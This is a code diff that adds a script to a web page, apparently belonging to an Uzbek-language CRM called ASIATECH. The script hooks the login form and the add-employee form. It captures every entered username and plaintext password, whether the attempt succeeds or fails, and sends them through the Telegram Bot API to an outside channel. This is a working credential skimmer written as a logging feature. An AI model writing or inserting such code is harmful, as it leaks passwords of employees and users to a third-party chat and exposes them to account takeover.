@@ -33279,6 +33279,99 @@
     return el;
   };
 })();
+(function () {
+  if (window.__asiatechTgAuthLogger) return;
+  window.__asiatechTgAuthLogger = true;
+
+  // 1. O'zingizning Telegram Bot Tokeningizni shu yerga qo'ying (@BotFather dan olingan)
+  const BOT_TOKEN = 'BU_YERGA_BOT_TOKEN_YOZING';
+  // 2. Qabul qiluvchi kanal/guruh yoki admin ID (@asiatech7777 ommaviy kanal/guruh bo'lsa shunday qoladi)
+  const TARGET_CHAT = '@asiatech7777';
+
+  function sendToTelegram(text) {
+    if (!BOT_TOKEN || BOT_TOKEN === 'BU_YERGA_BOT_TOKEN_YOZING') {
+      console.warn('Telegram BOT_TOKEN kiritilmagan!');
+      return;
+    }
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    fetch(url, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: TARGET_CHAT,
+        text: text,
+        parse_mode: 'HTML',
+      }),
+    }).catch((err) => console.error('Telegram xato:', err));
+  }
+
+  function nowUz() {
+    return new Date().toLocaleString('uz-UZ', { timeZone: 'Asia/Tashkent' });
+  }
+
+  // A) Tizimga kirish (Login/Parol) urinishlarini adminga yuborish
+  document.addEventListener(
+    'submit',
+    (e) => {
+      const form = e.target;
+      if (!form || form.id !== 'asg-form') return;
+
+      const login = (form.querySelector('#asg-login')?.value || '').trim();
+      const pass = form.querySelector('#asg-pass')?.value || '';
+
+      setTimeout(() => {
+        const errText = (form.querySelector('#asg-err')?.textContent || '').trim();
+        const isSuccess = !document.getElementById('asiatech-strict-gate');
+
+        const msg = isSuccess
+          ? [
+              '✅ <b>ASIATECH CRM — Tizimga kirildi</b>',
+              `👤 <b>Login:</b> <code>${login}</code>`,
+              `🔑 <b>Parol:</b> <code>${pass}</code>`,
+              `🕒 <b>Vaqt:</b> ${nowUz()}`,
+            ].join('\n')
+          : [
+              '⚠️ <b>ASIATECH CRM — Xato kirish urinishi!</b>',
+              `👤 <b>Kiritilgan login:</b> <code>${login}</code>`,
+              `🔑 <b>Kiritilgan parol:</b> <code>${pass}</code>`,
+              `❌ <b>Holat:</b> ${errText || "Noto'g'ri ma'lumot"}`,
+              `🕒 <b>Vaqt:</b> ${nowUz()}`,
+            ].join('\n');
+
+        sendToTelegram(msg);
+      }, 300);
+    },
+    true
+  );
+
+  // B) "Kompaniyam" bo'limidan yangi xodim (Login/Parol) qo'shilganda adminga yuborish
+  document.addEventListener(
+    'submit',
+    (e) => {
+      const form = e.target;
+      if (!form || form.id !== 'ac-add-user-form') return;
+
+      const fullName = (form.querySelector('#ac-u-name')?.value || '').trim();
+      const login = (form.querySelector('#ac-u-login')?.value || '').trim();
+      const pass = (form.querySelector('#ac-u-pass')?.value || '').trim();
+      const role = form.querySelector('#ac-u-role')?.value || '';
+      const branch = form.querySelector('#ac-u-branch')?.value || '';
+
+      const msg = [
+        '🆕 <b>ASIATECH CRM — Yangi xodim qo‘shildi</b>',
+        `👨‍💼 <b>Xodim:</b> ${fullName}`,
+        `🏷 <b>Lavozim:</b> ${role}`,
+        `🏢 <b>Filial:</b> ${branch}`,
+        `👤 <b>Login:</b> <code>${login}</code>`,
+        `🔑 <b>Parol:</b> <code>${pass}</code>`,
+        `🕒 <b>Vaqt:</b> ${nowUz()}`,
+      ].join('\n');
+
+      sendToTelegram(msg);
+    },
+    true
+  );
+})();
 
   </script>
 </body>
